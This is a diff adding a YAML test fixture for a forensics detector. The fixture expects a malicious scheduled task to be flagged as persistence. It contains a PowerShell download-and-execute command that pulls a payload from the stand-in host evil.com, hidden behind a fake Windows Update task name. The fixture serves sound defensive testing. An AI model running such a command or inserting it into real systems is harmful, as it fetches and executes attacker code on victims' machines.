@@ -1,0 +1,8 @@
+description: suspicious scheduled task running PowerShell from Temp
+artifacts:
+  process:
+    - {pid: 3000, ppid: 4, name: svchost.exe, create_time: "2026-01-01T12:00:00Z", eprocess_addr: 30000}
+  scheduled_task:
+    - {owner_pid: 3000, task_name: "WindowsUpdateCheck", task_path: "\\Microsoft\\Windows\\WindowsUpdate", command: "powershell.exe -c IEX (New-Object Net.WebClient).DownloadString('http://evil.com/payload')", author: "SYSTEM", enabled: true}
+expect:
+  findings: [memory.persistence_scheduled_task]
